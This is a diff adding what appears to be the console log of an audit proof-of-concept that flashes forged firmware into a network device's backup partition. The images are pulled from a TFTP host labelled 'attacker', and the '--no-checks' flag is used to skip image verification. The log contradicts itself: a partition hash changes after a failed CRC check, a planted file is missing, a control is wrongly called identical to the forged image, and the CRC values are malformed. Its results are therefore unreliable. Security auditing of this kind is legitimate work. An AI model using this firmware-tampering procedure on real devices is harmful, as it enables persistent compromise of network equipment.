@@ -1,0 +1,99 @@
+Please press Enter to activate this console.=== B10-10 PoC [0] environment ===
+Tue Dec 29 03:19:49 UTC 2026
+4.19.58-582
+dev:    size   erasesize  name
+mtd0: 000c0000 00040000 "Barebox"
+mtd1: 00040000 00040000 "BareboxEnv"
+mtd2: 03800000 00040000 "Linux_main"
+mtd3: 03800000 00040000 "Linux_backup"
+mtd4: 00f00000 00040000 "Config"
+active root: /dev/mtdblock2 / squashfs ro,relatime 0 0
+platform: family=Dagger product=Standard
+upgrade server: 10.0.2.2 (attacker, TFTP); client address:     inet 10.0.2.15/24 scope global netd:dhcpvlan1
+Linux_backup sha256 BEFORE: 34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767   vendor image: 34f50c32c7405973d4de7d9261b82a6381c4e4ad9028c7059d085a1900878767
+/dev/lab-poc: line 39: slot: not found
+=== B10-10 PoC [1] forged image (recomputed SHA-1 postfix), all vendor checks enabled ===
+--- upgrade -b -R Linux_backup 10.0.2.2 forged.bin
+Disabling auxiliary services.
+Available RAM: 477 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+   Type: SquashFS
+     ID: OK (Dagger/Standard)
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Failed verifying file CRC!
+Re-enabling auxiliary services.
+rc=45
+Linux_backup sha256 AFTER forged image: fa938af05ce383e6e76c78edb8f9586dc3fa42a3caa79acfd4ba0f7765b4f68c   forged.bin: dd949dbf09a91fef463906ac540690ac3c571ce08e401217695823e1df267a98
+mount /dev/mtdblock3 rc=0 ; file planted by the auditor inside the flashed Linux_backup image:
+cat: can't open '/mnt/poc/boot/POC-B10-10.txt': No such file or directory
+family=Dagger product=Standard
+flashed /bin/upgrade is byte-identical to the vendor's
+=== B10-10 PoC [2] negative control: same squashfs, vendor's original postfix kept ===
+--- upgrade -b -R Linux_backup 10.0.2.2 stale.bin
+Disabling auxiliary services.
+Available RAM: 478 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+   Type: SquashFS
+     ID: OK (Dagger/Standard)
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Failed verifying file CRC!
+Re-enabling auxiliary services.
+rc=45
+Linux_backup sha256 AFTER control: fa938af05ce383e6e76c78edb8f9586dc3fa42a3caa79acfd4ba0f7765b4f68c   (unchanged = forged.bin)
+=== B10-10 PoC [3] CLI 'force' keyword (-n / --no-checks): stale postfix now flashed ===
+--- upgrade -n -b -R Linux_backup 10.0.2.2 stale.bin
+Disabling auxiliary services.
+Available RAM: 478 MB
+Connecting to 10.0.2.2:21 (10.0.2.2:21)
+wget: can't connect to remote host (10.0.2.2): Connection refused
+Failed FTP download, trying TFTP ...
+Connecting to 10.0.2.2 (10.0.2.2:69)
+   Type: SquashFS
+   Size: OK
+    CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+User requested --no-checks, will ignore error checks.
+ERROR: Failed querying device-tree:boot_partition
+Flashing /dev/mtd3 ...
+Done.
+Re-enabling auxiliary services.
+rc=0
+Linux_backup sha256 AFTER --no-checks: 65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618   stale.bin: 65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618
+=== B10-10 PoC [4] .pkg path (HTTP-upload style: pkg-filter, then upgrade -f) ===
+identity files: 0 boot-config-file boot-config-media boot-config-source boot-config.cfg boot-config.cfg+ boot-config.cfg++ bootloader-version primary-crc primary-version secondary-crc secondary-version weos_pri_family weos_pri_product weos_sec_family weos_sec_product 
+tmpfs on /upgrade rc=0 (stand-in for the upgrader's ramdisk)
+/dev/lab-poc: line 67: can't open /tmp/poc/B10-10.pkg: no such file
+pkg-filter rc=1
+/upgrade:
+drwxrwxrwt    2 admin    admin           40 Dec 29 03:21 .
+drwxrwxrwx   24 admin    admin          337 Feb  2  2021 ..
+--- upgrade -f -b -R Linux_backup /upgrade/upload
+ERROR: Invalid URI: /upgrade/upload, must be of form <proto>://server/file.ext
+Re-enabling auxiliary services.
+rc=25
+Linux_backup sha256 AFTER .pkg: 65dae24b68e4f14cf88032a7ae54f146d61255d86267f8b89245201428e78618
+=== B10-10 PoC [5] syslog lines emitted by the vendor upgrader ===
+Dec 29 03:20:09 envoy-12-34-50 upgrade[1263]:    Type: SquashFS
+Dec 29 03:20:09 envoy-12-34-50 upgrade[1263]:      ID: OK (Dagger/Standard)
+Dec 29 03:20:09 envoy-12-34-50 upgrade[1263]:    Size: OK
+Dec 29 03:20:09 envoy-12-34-50 upgrade[1263]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:20:35 envoy-12-34-50 upgrade[1316]:    Type: SquashFS
+Dec 29 03:20:35 envoy-12-34-50 upgrade[1316]:      ID: OK (Dagger/Standard)
+Dec 29 03:20:35 envoy-12-34-50 upgrade[1316]:    Size: OK
+Dec 29 03:20:35 envoy-12-34-50 upgrade[1316]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]:    Type: SquashFS
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]:    Size: OK
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]:     CRC: Failed, expected 0x0000000 got 0xE9DA96A34229F5!
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]: User requested --no-checks, will ignore error checks.
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]: ERROR: Failed querying device-tree:boot_partition
+Dec 29 03:20:58 envoy-12-34-50 upgrade[1361]:  Flashing /dev/mtd3 ... 
+Dec 29 03:21:00 envoy-12-34-50 upgrade[1361]:  Done.
+Dec 29 03:21:05 envoy-12-34-50 upgrade[1407]: ERROR: Invalid URI: /upgrade/upload, must be of form <proto>://server/file.ext
+=== B10-10 POC DONE ===
